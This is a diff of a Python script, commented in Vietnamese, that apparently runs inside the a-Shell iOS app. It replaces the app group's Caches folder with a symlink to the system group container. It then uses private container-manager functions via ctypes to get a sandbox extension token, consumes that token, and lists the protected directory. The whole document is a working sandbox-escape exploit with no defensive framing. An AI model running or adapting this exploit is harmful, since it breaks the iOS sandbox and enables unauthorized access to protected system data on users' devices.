@@ -1,176 +1,127 @@
 #!/usr/bin/env python3
-# wqfiles_port.py v9 — scan mở rộng, token 3-arg, own container token, class 0-30, framework scan
-import os, sys, ctypes
+# wqfiles_port.py v10 — theo đúng WQAccess.m: xpc_string, operation_set_part/flags
+import os, sys, ctypes, shutil
 
 def p(*a): print(*a, flush=True)
 
+GROUP_ID = "group.AsheKube.a-Shell"
 GROUP_CONTAINER = "/private/var/mobile/Containers/Shared/AppGroup/92AF9389-16DE-4834-9D32-9B32AB0F8639"
 CACHES = f"{GROUP_CONTAINER}/Library/Caches"
-GROUP_ID = "group.AsheKube.a-Shell"
+TARGET = "/private/var/containers/Shared/SystemGroup"
 
 def main():
-    p("=== v9 ===")
+    p("=== v10 ===")
 
-    # 1. listdir qua symlink (follow -> target)
-    p("\n[1] listdir qua symlink:")
+    # 1. symlink Library/Caches -> TARGET
+    p(f"[1] symlink {CACHES} -> {TARGET}")
     try:
-        items = os.listdir(CACHES)
-        p(f"    OK: {len(items)} items")
-        for it in items[:5]: p(f"      {it}")
+        if os.path.islink(CACHES):
+            os.unlink(CACHES)
+        elif os.path.isdir(CACHES):
+            shutil.rmtree(CACHES)
+        elif os.path.exists(CACHES):
+            os.unlink(CACHES)
+        os.makedirs(os.path.dirname(CACHES), exist_ok=True)
+        os.symlink(TARGET, CACHES)
+        p("[+] symlink OK")
     except Exception as e:
-        p(f"    err: {e}")
+        p(f"[!] symlink err: {e}")
+        sys.exit(1)
 
+    # 2. load libs
     cm = ctypes.CDLL("/usr/lib/system/libsystem_containermanager.dylib")
+    xpc = ctypes.CDLL("/usr/lib/system/libxpc.dylib")
+    sb = ctypes.CDLL("/usr/lib/system/libsystem_sandbox.dylib")
 
-    # 2. Scan symbol mở rộng
-    p("\n[2] Symbol scan:")
-    candidates = [
-        "container_query_set_part",
-        "container_query_set_part_domain",
-        "container_query_set_part_for_path",
-        "container_query_set_sandbox_extension_type",
-        "container_query_set_extension_type",
-        "container_query_set_legacy_extension_policy",
-        "container_query_set_legacy_persona_policy",
-        "container_query_set_extensions_use_proxied_client",
-        "container_query_set_extensions_policy_uses_proxied_client",
-        "container_query_set_include_info",
-        "container_query_set_include_path",
-        "container_query_set_include_creator",
-        "container_query_set_include_user_managed_assets_rel_path",
-        "container_query_set_include_other_owners",
-        "container_query_set_transient",
-        "container_query_set_global",
-        "container_query_set_identifier",
-        "container_query_set_path",
-        "container_query_result_get_sandbox_token",
-        "container_query_result_get_token",
-        "container_query_result_get_sandbox_extension",
-        "container_query_result_get_container",
-        "container_query_result_get_containers",
-        "container_query_result_get_info",
-        "container_query_result_copy_sandbox_token",
-        "container_copy_sandbox_token",
-        "container_copy_path",
-        "container_get_path",
-        "container_create_from_path",
-        "container_copy_from_path",
-        "container_get_identifier",
-        "container_copy_identifier",
-        "container_get_class",
-    ]
-    for sym in candidates:
-        if hasattr(cm, sym):
-            p(f"    YES {sym}")
+    # 3. check symbols
+    p("\n[2] Symbol check:")
+    for sym in ["container_query_create",
+                "container_query_set_class",
+                "container_query_set_group_identifiers",
+                "container_query_operation_set_part",
+                "container_query_operation_set_flags",
+                "container_query_get_single_result",
+                "container_query_free",
+                "container_copy_sandbox_token",
+                "container_object_get_path"]:
+        p(f"    {sym}: {hasattr(cm, sym)}")
+    p(f"    xpc_string_create: {hasattr(xpc, 'xpc_string_create')}")
+    p(f"    sandbox_extension_consume: {hasattr(sb, 'sandbox_extension_consume')}")
 
-    # 3. Setup prototypes
+    # 4. prototypes
     cm.container_query_create.restype = ctypes.c_void_p
     cm.container_query_create.argtypes = []
     cm.container_query_set_class.restype = None
-    cm.container_query_set_class.argtypes = [ctypes.c_void_p, ctypes.c_uint]
+    cm.container_query_set_class.argtypes = [ctypes.c_void_p, ctypes.c_uint64]
     cm.container_query_set_group_identifiers.restype = None
     cm.container_query_set_group_identifiers.argtypes = [ctypes.c_void_p, ctypes.c_void_p]
+    cm.container_query_operation_set_part.restype = None
+    cm.container_query_operation_set_part.argtypes = [ctypes.c_void_p, ctypes.c_uint64]
+    cm.container_query_operation_set_flags.restype = None
+    cm.container_query_operation_set_flags.argtypes = [ctypes.c_void_p, ctypes.c_uint64]
     cm.container_query_get_single_result.restype = ctypes.c_void_p
     cm.container_query_get_single_result.argtypes = [ctypes.c_void_p]
     cm.container_query_free.restype = None
     cm.container_query_free.argtypes = [ctypes.c_void_p]
-    cm.container_copy_path.restype = ctypes.c_char_p
-    cm.container_copy_path.argtypes = [ctypes.c_void_p]
     cm.container_copy_sandbox_token.restype = ctypes.c_char_p
+    cm.container_copy_sandbox_token.argtypes = [ctypes.c_void_p]
+    cm.container_object_get_path.restype = ctypes.c_char_p
+    cm.container_object_get_path.argtypes = [ctypes.c_void_p]
+    xpc.xpc_string_create.restype = ctypes.c_void_p
+    xpc.xpc_string_create.argtypes = [ctypes.c_char_p]
+    sb.sandbox_extension_consume.restype = ctypes.c_int64
+    sb.sandbox_extension_consume.argtypes = [ctypes.c_char_p]
 
-    cf = ctypes.CDLL("/System/Library/Frameworks/CoreFoundation.framework/CoreFoundation")
-    kCFStringEncodingUTF8 = 0x08000100
-    cf.CFStringCreateWithCString.restype = ctypes.c_void_p
-    cf.CFStringCreateWithCString.argtypes = [ctypes.c_void_p, ctypes.c_char_p, ctypes.c_uint32]
-    cf.CFArrayCreate.restype = ctypes.c_void_p
-    cf.CFArrayCreate.argtypes = [ctypes.c_void_p, ctypes.POINTER(ctypes.c_void_p), ctypes.c_long, ctypes.c_void_p]
-
-    def make_cfarr(s):
-        cfstr = cf.CFStringCreateWithCString(None, s.encode(), kCFStringEncodingUTF8)
-        arr = (ctypes.c_void_p * 1)(cfstr)
-        return cf.CFArrayCreate(None, arr, 1, None)
-
-    cfarr_group = make_cfarr(GROUP_ID)
-
-    # 4. Token arg experiments trên group query result
-    p("\n[3] Token args trên group query result:")
-    q = cm.container_query_create()
-    cm.container_query_set_class(q, 7)
-    cm.container_query_set_group_identifiers(q, cfarr_group)
-    r = cm.container_query_get_single_result(q)
-    p(f"    r={r}")
-    if r:
-        cp = cm.container_copy_path(r)
-        p(f"    copy_path: {cp}")
-
-        cm.container_copy_sandbox_token.argtypes = [ctypes.c_void_p]
-        p(f"    1-arg: {cm.container_copy_sandbox_token(r)}")
-
-        cm.container_copy_sandbox_token.argtypes = [ctypes.c_void_p, ctypes.c_uint]
-        found = False
-        for part in range(0, 12):
-            t = cm.container_copy_sandbox_token(r, part)
-            if t:
-                p(f"    2-arg part={part}: {t[:60]}")
-                found = True
-                break
-        if not found:
-            p("    2-arg: all None")
-
-        cm.container_copy_sandbox_token.argtypes = [ctypes.c_void_p, ctypes.c_uint, ctypes.c_void_p]
-        found = False
-        for part in range(0, 12):
-            t = cm.container_copy_sandbox_token(r, part, None)
-            if t:
-                p(f"    3-arg part={part}: {t[:60]}")
-                found = True
-                break
-        if not found:
-            p("    3-arg: all None")
-
-    cm.container_query_free(q)
-
-    # 5. Class 2 — own app container — token có hoạt động không?
-    p("\n[4] Class 2 (own app) token test:")
-    q = cm.container_query_create()
-    cm.container_query_set_class(q, 2)
-    cm.container_query_set_group_identifiers(q, cfarr_group)
-    r = cm.container_query_get_single_result(q)
-    p(f"    r={r}")
-    if r:
-        cp = cm.container_copy_path(r)
-        p(f"    copy_path: {cp}")
-        cm.container_copy_sandbox_token.argtypes = [ctypes.c_void_p]
-        t = cm.container_copy_sandbox_token(r)
-        p(f"    token: {t[:60] if t else None}")
-    cm.container_query_free(q)
-
-    # 6. Scan class 0-30 với group id
-    p("\n[5] Classes 0-30 với group id:")
-    for cls in range(0, 31):
+    # 5. Query + token với cả 2 flags
+    token = None
+    FLAGS_STANDARD = 0x0000008000000000
+    FLAGS_ALT      = 0x0000000800000000
+    for label, flags in [("standard", FLAGS_STANDARD), ("alt", FLAGS_ALT)]:
+        p(f"\n[3] Query flags={label} ({hex(flags)})")
         q = cm.container_query_create()
-        cm.container_query_set_class(q, cls)
-        cm.container_query_set_group_identifiers(q, cfarr_group)
-        r = cm.container_query_get_single_result(q)
-        if r:
-            cp = cm.container_copy_path(r)
-            p(f"    cls={cls}: path={cp}")
-        cm.container_query_free(q)
-
-    # 7. Scan private container frameworks
-    p("\n[6] Scan private container frameworks:")
-    for fw in ["ContainerManagerCommon", "ContainerManagerUser", "ContainerManagerSystem", "MobileContainerManager"]:
-        path = f"/System/Library/PrivateFrameworks/{fw}.framework/{fw}"
+        if not q:
+            p("    query = NULL")
+            continue
         try:
-            lib = ctypes.CDLL(path)
-            for sym in ["container_query_set_part", "container_query_result_get_sandbox_token",
-                        "container_copy_sandbox_token", "container_copy_path"]:
-                if hasattr(lib, sym):
-                    p(f"    {fw}: YES {sym}")
-        except OSError as e:
-            p(f"    {fw}: err {e}")
+            ident = xpc.xpc_string_create(GROUP_ID.encode())
+            cm.container_query_set_class(q, 7)
+            cm.container_query_set_group_identifiers(q, ident)
+            cm.container_query_operation_set_part(q, 3)
+            cm.container_query_operation_set_flags(q, flags)
+            r = cm.container_query_get_single_result(q)
+            p(f"    result={r}")
+            if r:
+                path = cm.container_object_get_path(r)
+                p(f"    path={path}")
+                tok = cm.container_copy_sandbox_token(r)
+                p(f"    token={tok[:60] if tok else None}")
+                if tok:
+                    token = tok
+                    break
+        finally:
+            cm.container_query_free(q)
 
-    p("\n=== done ===")
+    if not token:
+        p("\n[!] Không lấy được token qua cả hai flags")
+        sys.exit(2)
+
+    # 6. Consume
+    p(f"\n[4] Consume token: {token[:60]!r}...")
+    handle = sb.sandbox_extension_consume(token)
+    p(f"    handle={handle}")
+    if handle < 0:
+        p("[!] consume thất bại")
+        sys.exit(3)
+
+    # 7. Test access
+    p(f"\n[5] Kiểm tra listdir {TARGET}")
+    try:
+        items = os.listdir(TARGET)
+        p(f"[+] THÀNH CÔNG: {len(items)} mục")
+        for it in items[:10]:
+            p(f"    {it}")
+    except Exception as e:
+        p(f"[!] Không truy cập được: {e}")
 
 if __name__ == "__main__":
     main()
